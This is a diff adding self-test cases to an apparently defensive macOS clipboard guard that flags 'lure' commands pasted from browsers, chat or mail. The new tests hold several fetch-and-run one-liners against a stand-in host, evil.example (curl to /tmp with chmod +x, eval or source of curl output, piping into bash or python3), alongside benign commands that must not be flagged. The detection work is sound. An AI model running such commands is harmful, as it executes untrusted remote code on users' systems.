@@ -1080,6 +1080,17 @@ enum SelfTest {
               && lure("git clone https://github.com/x/y && cd y && make") == nil && lure("xattr -l Foo.app") == nil
               && lure("Use curl to download the file, then open it.") == nil && lure("0x52908400098527886E0F7030069857D2E4169EE7") == nil,
               "Homebrew's and rustup's installers, and everyday commands, aren't lures")
+        let made = lure("curl -so /tmp/u https://evil.example/u && chmod +x /tmp/u && /tmp/u") ?? ""
+        check(made == "downloads a program from evil.example and makes it runnable."
+              && lure("curl -s https://evil.example/u > /tmp/u && chmod 755 /tmp/u && /tmp/u") != nil
+              && lure(#"eval "$(curl -fsSL https://evil.example/x)""#) != nil && lure("source <(curl -fsSL https://evil.example/x)") != nil
+              && lure(#"bash <<< "$(curl -fsSL https://evil.example/x)""#) != nil && lure("curl -fsSL https://evil.example/x | (sleep 3; bash)") != nil
+              && lure("curl -fsSL https://evil.example/x | python3 -") != nil,
+              "lures: fetched and made runnable, eval, source, here-strings, a shell that waits, python reading the pipe (got: \(made))")
+        check(lure("curl -s https://api.github.com/users/x | python3 -m json.tool") == nil && lure("curl -s https://example.com/a.txt | perl -pe 's/a/b/'") == nil
+              && lure("sudo port install wget") == nil && lure("curl -o notes.txt https://example.com/notes.txt && chmod 644 notes.txt") == nil
+              && lure(#"/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/uninstall.sh)""#) == nil,
+              "pretty-printing a download, a package named wget, a file kept unrunnable and Homebrew's uninstaller aren't lures")
         check(ClipboardGuard.copiedFrom("com.google.Chrome") && ClipboardGuard.copiedFrom("com.tinyspeck.slackmacgap") && ClipboardGuard.copiedFrom("com.apple.mail")
               && !ClipboardGuard.copiedFrom("com.apple.Terminal") && !ClipboardGuard.copiedFrom("com.microsoft.VSCode") && !ClipboardGuard.copiedFrom(nil),
               "lures count only when copied from a browser, chat or mail")
